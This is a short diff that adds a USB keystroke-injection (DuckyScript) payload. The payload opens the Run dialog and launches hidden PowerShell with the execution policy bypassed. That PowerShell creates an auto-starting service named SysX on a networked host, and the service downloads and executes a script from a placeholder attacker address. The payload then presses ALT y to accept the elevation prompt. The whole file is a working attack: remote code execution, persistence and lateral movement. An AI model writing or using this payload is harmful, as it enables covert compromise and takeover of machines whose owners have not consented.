@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$b='powershell -w hidden -nop -ep bypass -c
+STRING  IEX((New-Object Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))';sc
+STRING  \\192.168.1.50 create SysX binPath= $b start= auto"
+ENTER
+DELAY 2500
+ALT y
